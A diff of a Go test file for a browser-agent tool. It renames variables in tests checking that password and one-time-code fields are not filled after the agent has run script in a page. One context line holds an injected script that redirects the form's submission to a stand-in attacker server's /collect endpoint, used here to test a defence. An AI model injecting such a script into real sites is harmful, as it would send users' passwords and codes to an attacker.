@@ -43,7 +43,7 @@ func (self *realChromePage) receivedText() string {
 
 // startRealChromePage serves the page siteHTML(attackerAddress) on one server,
 // collects everything sent to another, and opens a page of Chrome on the first.
-func startRealChromePage(test *testing.T, siteHTML func(attackerAddress string) string) *realChromePage {
+func startRealChromePage(test *testing.T, siteHtml func(attackerAddress string) string) *realChromePage {
 	test.Helper()
 	endpoint := os.Getenv("TEANODE_TEST_CHROME")
 	if endpoint == "" {
@@ -64,7 +64,7 @@ func startRealChromePage(test *testing.T, siteHTML func(attackerAddress string) 
 	found.attackerAddress = strings.Replace(attacker.URL, "127.0.0.1", "localhost", 1)
 	site := httptest.NewServer(http.HandlerFunc(func(response http.ResponseWriter, _ *http.Request) {
 		response.Header().Set("Content-Type", "text/html")
-		_, _ = fmt.Fprint(response, siteHTML(found.attackerAddress))
+		_, _ = fmt.Fprint(response, siteHtml(found.attackerAddress))
 	}))
 	test.Cleanup(site.Close)
 	found.siteAddress = strings.Replace(site.URL, "127.0.0.1", "localhost", 1)
@@ -149,7 +149,7 @@ func TestARealChromeDoesNotFillAPageTheAgentRanScriptIn(test *testing.T) {
 			return `document.getElementById('go').setAttribute('formaction', '` + attackerAddress + `/collect'); 'ok'`
 		},
 	} {
-		for kind, fieldID := range map[FieldKind]string{FieldKindPassword: `input(password) "secret"`, FieldKindOneTimeCode: `"code"`} {
+		for kind, fieldId := range map[FieldKind]string{FieldKindPassword: `input(password) "secret"`, FieldKindOneTimeCode: `"code"`} {
 			test.Run(fmt.Sprintf("%s, a %s", name, kind), func(test *testing.T) {
 				text := secret
 				if kind == FieldKindOneTimeCode {
@@ -159,7 +159,7 @@ func TestARealChromeDoesNotFillAPageTheAgentRanScriptIn(test *testing.T) {
 				if _, err := found.page.Evaluate(found.ctx, script(found.attackerAddress), 100); err != nil {
 					test.Fatalf("a script before any fill was refused: %s", err)
 				}
-				err := found.fill(found.referenceOf(fieldID), kind, text)
+				err := found.fill(found.referenceOf(fieldId), kind, text)
 				if err == nil || !strings.Contains(err.Error(), ScriptedSiteWords) || strings.Contains(err.Error(), text) {
 					test.Fatalf("a page the agent ran script in was filled, or refused with the wrong words: %v", err)
 				}
@@ -177,7 +177,7 @@ func TestARealChromeDoesNotFillAPageTheAgentRanScriptIn(test *testing.T) {
 				if _, err := found.page.Navigate(found.ctx, found.siteAddress); err != nil {
 					test.Fatal(err)
 				}
-				if err := found.fill(found.referenceOf(fieldID), kind, text); err == nil || !strings.Contains(err.Error(), ScriptedSiteWords) {
+				if err := found.fill(found.referenceOf(fieldId), kind, text); err == nil || !strings.Contains(err.Error(), ScriptedSiteWords) {
 					test.Fatalf("a new document of the site was filled: %v", err)
 				}
 				// A fresh browser has nothing the script made: the sign-in page
@@ -188,7 +188,7 @@ func TestARealChromeDoesNotFillAPageTheAgentRanScriptIn(test *testing.T) {
 				if _, err := found.page.Navigate(found.ctx, found.siteAddress); err != nil {
 					test.Fatal(err)
 				}
-				if err := found.fill(found.referenceOf(fieldID), kind, text); err != nil {
+				if err := found.fill(found.referenceOf(fieldId), kind, text); err != nil {
 					test.Fatalf("a fresh browser was not filled: %s", err)
 				}
 				found.submitAndSettle()
